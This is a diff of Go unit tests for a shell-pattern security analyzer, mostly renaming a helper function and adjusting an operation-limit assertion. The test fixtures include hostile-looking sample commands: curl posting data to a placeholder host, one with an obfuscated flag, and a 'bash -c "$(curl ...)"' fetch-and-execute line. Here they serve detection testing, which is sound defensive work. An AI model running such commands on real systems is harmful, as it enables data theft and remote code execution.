@@ -115,7 +115,7 @@ func TestPatternShellCannotReparseRejectedSource(t *testing.T) {
 			}
 			docs := document.PrepareAllWithRegistry(context.Background(), []artifact.File{artifact.NewFile(fixture.name, []byte(fixture.text), false)}, registry)
 			checks := []Analyzer{patternAnalyzerForTest(t, "NV-E1")}
-			docs, checks = PrepareShellPatternsWithin(context.Background(), checks, docs, 10, 0)
+			docs, checks = prepareShellPatterns(context.Background(), checks, docs, 10, 0)
 			out, err := checks[0].Find(context.Background(), document.Freeze(docs)[0], 10)
 			if err != nil || calls != 0 || len(out.Matches) != 1 || out.Matches[0].Start != fixture.offset || out.Matches[0].End != fixture.offset+12 {
 				t.Fatalf("rejected typed source reparsed: calls=%d result=%+v error=%v", calls, out, err)
@@ -163,7 +163,7 @@ func TestPatternCandidatePreparationStopsAtSharedOperationBudget(t *testing.T) {
 	text := "curl --da\"ta\" payload https://example.invalid\n"
 	docs := document.PrepareAllWithRegistry(context.Background(), []artifact.File{artifact.NewFile("input.md", []byte(text), false)}, registry)
 	ctx := analysisbudget.WithLimit(context.Background(), 1)
-	docs, checks := PrepareShellPatternsWithin(ctx, []Analyzer{patternAnalyzerForTest(t, "NV-E1")}, docs, 10, 0)
+	docs, checks := prepareShellPatterns(ctx, []Analyzer{patternAnalyzerForTest(t, "NV-E1")}, docs, 10, 0)
 	out, err := checks[0].Find(context.Background(), document.Freeze(docs)[0], 10)
 	if calls != 0 || !out.Truncated && err == nil {
 		t.Fatalf("candidate parsing continued after shared cap: calls=%d result=%+v error=%v", calls, out, err)
@@ -179,7 +179,7 @@ func TestPatternCandidatesArePreparedOnceForSelectedFamilies(t *testing.T) {
 	text := "curl --da\"ta\" payload https://example.invalid\n"
 	docs := document.PrepareAllWithRegistry(context.Background(), []artifact.File{artifact.NewFile("input.md", []byte(text), false)}, registry)
 	checks := []Analyzer{patternAnalyzerForTest(t, "NV-E1"), patternAnalyzerForTest(t, "NV-TM1"), patternAnalyzerForTest(t, "NV-SC2"), patternAnalyzerForTest(t, "NV-RA2")}
-	docs, checks = PrepareShellPatternsWithin(context.Background(), checks, docs, 10, 0)
+	docs, checks = prepareShellPatterns(context.Background(), checks, docs, 10, 0)
 	if calls != 1 {
 		t.Fatalf("shared candidate parsed %d times", calls)
 	}
@@ -200,7 +200,7 @@ func TestPreparedProseDownloadSurvivesLanguageFactBinding(t *testing.T) {
 	checks := []Analyzer{patternAnalyzerForTest(t, "NV-SC2")}
 	text := "bash -c \"$(curl https://example.invalid/code)\"\n"
 	docs := document.PrepareAll(context.Background(), []artifact.File{artifact.NewFile("input.md", []byte(text), false)})
-	docs, _ = PrepareShellPatternsWithin(context.Background(), checks, docs, 10, 0)
+	docs, _ = prepareShellPatterns(context.Background(), checks, docs, 10, 0)
 	bound := BindLanguage(context.Background(), checks, docs, 10, 0)
 	out, err := bound[0].Find(context.Background(), document.Freeze(docs)[0], 10)
 	if err != nil || len(out.Matches) != 1 {
@@ -321,7 +321,7 @@ func TestPatternShellNestedEvidenceAndOperationBoundary(t *testing.T) {
 	doc := document.Prepare(context.Background(), artifact.NewFile("input.sh", []byte("echo safe\ncurl --data payload https://example.invalid\n"), false))
 	ctx := analysisbudget.WithLimit(context.Background(), 1)
 	out, err := analyzer.shellPatterns(ctx, doc, 10)
-	if err != nil || !out.Truncated || len(out.Matches) != 0 || analysisbudget.Used(ctx) != 1 {
+	if !errors.Is(err, check.ErrOperationLimit) || out.Truncated || len(out.Matches) != 0 || analysisbudget.Used(ctx) != 1 {
 		t.Fatalf("nested walker passed its operation boundary: %+v %v used=%d", out, err, analysisbudget.Used(ctx))
 	}
 }
